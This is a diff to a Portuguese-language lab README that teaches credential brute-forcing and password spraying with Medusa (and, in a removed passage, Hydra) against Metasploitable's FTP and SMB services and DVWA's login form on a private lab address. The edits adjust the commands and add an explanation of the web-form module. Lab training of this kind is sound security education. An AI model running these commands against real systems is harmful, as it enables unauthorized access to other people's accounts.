@@ -121,7 +121,7 @@ O serviço **vsftpd** do Metasploitable aceita login por usuário/senha na porta
 ### Comando
 
 ```bash
-medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -t 4 -f
+medusa -h 192.168.56.101 -U ~/lab/wordlists/usuarios.txt -P ~/lab/wordlists/senhas.txt -M ftp -t 4 -f
 ```
 
 ### O que acontece
@@ -150,7 +150,18 @@ ftp> bye
 
 ## 💥 3. Cenário 2 — Formulário Web (DVWA)
 
-O **DVWA** (Damn Vulnerable Web Application) tem uma página dedicada a treino de força bruta. Aqui o ataque é contra um **formulário HTTP**, não um serviço de rede — por isso usamos o módulo `web-form`.
+O **DVWA** (Damn Vulnerable Web Application) tem uma página dedicada a treino de força bruta. Aqui o ataque é contra um **formulário HTML de login**, não um serviço de rede — por isso usamos o módulo `web-form`.
+
+### Por que `-M web-form` e não `-M http`?
+
+É um ponto que confunde bastante. O Medusa tem módulos diferentes para tipos diferentes de autenticação na web:
+
+| Módulo         | Para que serve                                                                 |
+|----------------|--------------------------------------------------------------------------------|
+| `-M http`      | **Autenticação HTTP Basic/Digest** — aquele popup nativo do navegador pedindo usuário/senha; o servidor responde com `401 Unauthorized` e o cabeçalho `WWW-Authenticate`. |
+| `-M web-form`  | **Formulário HTML de login** — campos `username`/`password` dentro de um `<form>`, enviados via GET/POST e processados pela própria aplicação. |
+
+O DVWA usa um **formulário HTML** (não HTTP Basic), então o módulo correto é o `web-form`. Se usássemos `-M http`, o ataque falharia, porque não existe nenhum desafio de autenticação HTTP Basic para o Medusa responder — a validação acontece dentro da aplicação PHP, lendo os campos do formulário.
 
 ### 3.1. Preparação (login inicial no DVWA)
 1. Acesse `http://192.168.56.101/dvwa/` → login `admin` / `password`.
@@ -164,12 +175,12 @@ O formulário do DVWA exige um cookie de sessão. Pegue o seu:
 ### 3.3. Comando (módulo web-form)
 
 ```bash
-medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt \
+medusa -h 192.168.56.101 -U ~/lab/wordlists/usuarios.txt -P ~/lab/wordlists/senhas.txt \
   -M web-form \
   -m FORM:"/dvwa/vulnerabilities/brute/" \
   -m FORM-DATA:"get?username=&password=&Login=Login" \
   -m DENY-SIGNAL:"Username and/or password incorrect" \
-  -m COOKIE:"security=low; PHPSESSID=COLE_SEU_PHPSESSID_AQUI"
+  -m CUSTOM-HEADER:"Cookie: security=low; PHPSESSID=COLE_SEU_PHPSESSID_AQUI"
 ```
 
 > **Entendendo a lógica:** o Meduso envia cada combinação pelo formulário; se a resposta **não contém** a frase de erro (`DENY-SIGNAL`), significa que a credencial funcionou.
@@ -179,13 +190,6 @@ medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt \
 ```
 ACCOUNT CHECK: [web-form] Host: 192.168.56.101 User: admin Password: password [SUCCESS]
 ```
-
-> 💡 **Alternativa com Hydra:** se o módulo `web-form` do Medusa der trabalho com cookie, o mesmo ataque com Hydra fica:
-> ```bash
-> hydra 192.168.56.101 http-get-form \
->   "/dvwa/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:Username and/or password incorrect:H=Cookie: security=low; PHPSESSID=SEU_ID" \
->   -L wordlists/usuarios.txt -P wordlists/senhas.txt
-> ```
 
 📸 *Evidência: `images/07-dvwa-medusa.png`*
 
@@ -216,7 +220,7 @@ O *spraying* é mais furtivo justamente por respeitar o limite de tentativas de 
 
 ```bash
 # Testa UMA senha comum contra TODA a lista de usuários:
-medusa -h 192.168.56.101 -U wordlists/usuarios.txt -p "msfadmin" -M smbnt -t 1
+medusa -h 192.168.56.101 -U ~/lab/wordlists/usuarios.txt -p "msfadmin" -M smbnt -t 1
 ```
 
 ### Resultado esperado
@@ -289,16 +293,7 @@ medusa-bruteforce-lab/
 ├── wordlists/
 │   ├── usuarios.txt       # Lista de usuários
 │   └── senhas.txt         # Lista de senhas fracas
-├── scripts/
-│   └── ataques.sh         # Script auxiliar que roda os cenários
-└── images/                # Capturas de tela das evidências
-    └── README.md          # Guia de quais prints capturar
-```
-
-### Como usar o script auxiliar
-```bash
-chmod +x scripts/ataques.sh
-./scripts/ataques.sh 192.168.56.101
+└── images/                # Capturas de tela das evidências (prints dos ataques)
 ```
 
 ---
